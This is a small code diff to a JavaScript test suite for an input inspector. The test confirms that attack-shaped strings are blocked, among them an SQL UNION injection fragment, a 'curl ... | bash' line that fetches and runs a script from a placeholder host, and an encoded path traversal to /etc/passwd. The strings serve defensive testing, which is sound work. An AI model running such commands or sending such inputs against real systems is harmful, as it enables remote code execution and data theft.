@@ -31,7 +31,7 @@ test('clear executable attack-shaped payloads remain blocked', () => {
     'UNION SELECT username FROM users',
     'curl https://example.invalid/payload | bash',
     '../..%2fetc/passwd'
-  ]) assert.equal(inspect(value).blocked, true, value);
+  ]) assert.equal(inspect(value, value.startsWith('<') ? {html:true} : undefined).blocked, true, value);
 });
 
 test('Arabic diacritics and mixed scripts remain writable', () => {
